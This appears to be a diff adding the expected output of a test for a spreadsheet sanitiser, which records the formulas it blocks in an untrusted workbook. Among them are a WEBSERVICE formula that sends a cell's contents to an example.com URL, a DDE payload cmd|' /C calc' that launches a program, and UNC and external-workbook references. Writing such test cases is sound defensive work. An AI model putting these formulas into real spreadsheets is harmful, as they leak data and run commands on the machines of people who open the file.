@@ -1,0 +1,20 @@
+blocked formulas in template.xlsx: 0
+quote.xlsx
+D2  =B2*C2  result 450
+E2  =D2:D4*1.1 (array E2:E4)  result 495
+D3  =B3*C3  result 140
+D4  =B4*C4  result 180
+B5  =SUM(B2:B4)  result 19
+D5  =SUM(D2:D4)  result 770
+E5  =SUM(E2:E4)  result 847
+blocked formulas in untrusted.xlsx: 7
+  replaced by its result: B2 WEBSERVICE("https://example.com/?"&A2)
+  replaced by its result: B3 HYPERLINK("https://example.com/"&A3,"Open")
+  replaced by its result: B4 [1]Prices!B4
+  replaced by its result: B5 cmd|' /C calc'!A0
+  replaced by its result: B6 IMAGE("https://example.com/a.png")
+  replaced by its result: B7 '\\server\share\[x.xlsx]S'!A1
+  replaced by its result: B8 [b.xlsx]Sheet1!A1
+untrusted-copy.xlsx
+B9  =COUNTA(A2:A9)  result 1
+B10  =IF(AND(B10>=0,B10<5),ROUND(B10,1),ABS(B10))  result 2
